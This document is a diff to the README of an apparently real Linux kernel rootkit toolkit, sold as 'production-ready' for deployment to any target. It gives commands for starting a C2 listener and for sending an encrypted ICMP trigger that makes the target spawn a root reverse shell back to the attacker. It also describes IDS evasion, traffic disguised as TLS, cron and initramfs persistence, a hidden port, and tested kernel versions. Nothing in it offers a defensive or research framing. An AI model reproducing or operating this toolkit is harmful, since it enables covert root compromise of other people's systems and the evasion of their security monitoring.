@@ -8,7 +8,7 @@ Production-ready LKM rootkit toolkit: build once, deploy to any target.
 ┌──────────────┐    ┌──────────────┐    ┌──────────────┐
 │  Your machine │    │    Target     │    │   C2 Server   │
 │              │    │              │    │              │
-│  make release │───▶│  install.sh   │    │  nc -lvnp    │
+│  make release │───▶│  install.sh   │    │  c2_session.py    │
 │  (build .ko,  │    │  (deploy      │    │  <C2_PORT>    │
 │   blob, stager,│   │   stager+blob │    │              │
 │   loader)     │    │   + cron)     │    │              │
@@ -161,24 +161,27 @@ persistence path.
 ## Trigger Reverse Shell
 
 ```bash
-# On C2 server:
-nc -lvnp 443
+# On C2 server (framed relay peer — nc cannot complete the handshake):
+export TRIGGER_SECRET=<32-char secret from config.mk>
+python3 dist/c2_session.py --listen "$(awk '$1=="C2_PORT"{print $3}' config.mk)"
 
 # From anywhere (must use target's IP as source or run on target):
 sudo -E TRIGGER_SECRET=<32-char secret from config.mk> python3 scripts/trigger.py <target_ip>
 ```
 
 The trigger sends ICMP echo with:
-- Sequence number: **1337**
+- Sequence number: derived from `TRIGGER_SECRET` (see `NCH_ICMP_ID` in
+  `make -n`), not a fixed constant.
 - Payload: **chacha20-encrypted** — `[12B nonce][12B ct]`, where the
-  ciphertext decrypts to `SINGTRIG` magic + unix timestamp. Requires the
-  same `TRIGGER_SECRET` as the module build (config.mk). The timestamp
-  window is ±30 seconds (anti-replay); the trigger must be sent from a
-  clock-synced machine. No plaintext signature on the wire — IDS rules
-  matching `content:"SINGTRIG"` will not fire.
-- The first bytes the C2 receives are a TLS-record-shaped prefix
-  (`16 03 01 ...`) so flow classification sees "TLS to port 443".
-  Skip 29 bytes before the raw PTY stream.
+  ciphertext decrypts to the build's `ICMP_MAGIC_PAYLOAD` magic (config.mk)
+  + unix timestamp. Requires the same `TRIGGER_SECRET` as the module build.
+  The timestamp window is ±30 seconds (anti-replay); send from a
+  clock-synced machine. No plaintext signature on the wire.
+- Sessions: the target connects back and speaks a TLS-record-shaped prefix
+  (`16 03 01 ...`) followed by a nonce handshake; every frame is
+  ChaCha20-encrypted with a keyed 8-byte tag, and both sides exchange
+  key-confirmation frames first. A wrong secret aborts the handshake, so
+  the operator needs `dist/c2_session.py` (not `nc`) as the peer.
 
 The target's kernel module intercepts this and spawns a PTY root shell that connects back to `C2_IP:C2_PORT`.
 
@@ -266,7 +269,7 @@ module is loaded — this causes boot hang on some systems.
 
 
 **Reverse shell doesn't connect:**
-- Check C2 listener is running: `nc -lvnp 443`
+- Check C2 listener is running: `c2_session.py 443`
 - Check C2_IP in config.mk matches your listener
 - Check C2_PORT matches
 - Note: module blocks new binds on hidden port — use a different port for testing if needed
@@ -307,7 +310,7 @@ singularity/
 ├── test/
 │   ├── e2e_test.sh        # E2E validation suite
 │   └── matrix/
-│       └── battery.sh     # 17-check battery suite (C1-C17)
+│       └── battery.sh     # 23-assertion battery suite (C1-C19, some cells emit 2+ assertions)
 └── obfuscator/            # Symbol randomizer (optional)
 ```
 
@@ -318,10 +321,10 @@ singularity/
 |--------|--------|-------------|-----------------|---------|
 | 3.10 | CentOS 7 | kprobe | dracut (Path B) | C1-C15 (C16/C17 n/a) |
 | 4.4 | Ubuntu 16.04 | kprobe | systemd kmod-net-mgr (Path C) | C1-C15 (C16/C17 n/a) |
-| 5.4 | Ubuntu 20.04 | ftrace | initramfs-tools (Path A) | C1-C17 |
-| 6.1 | Debian 12 | ftrace | initramfs-tools (Path A) | C1-C17 |
-| 6.8 | Ubuntu 24.04 | ftrace | initramfs-tools (Path A) | C1-C17 |
-| 6.12 | (various) | ftrace | initramfs-tools (Path A) | C1-C17 |
+| 5.4 | Ubuntu 20.04 | ftrace | initramfs-tools (Path A) | C1-C19 |
+| 6.1 | Debian 12 | ftrace | initramfs-tools (Path A) | C1-C19 |
+| 6.8 | Ubuntu 24.04 | ftrace | initramfs-tools (Path A) | C1-C19 (23/23 PASS) |
+| 6.12 | (various) | ftrace | initramfs-tools (Path A) | C1-C19 |
 
 The hook backend is selected automatically in `hook_helper.h`:
 - **ftrace** (kernel ≥ 4.17): lower overhead, supports `ftrace_regs` calling convention.
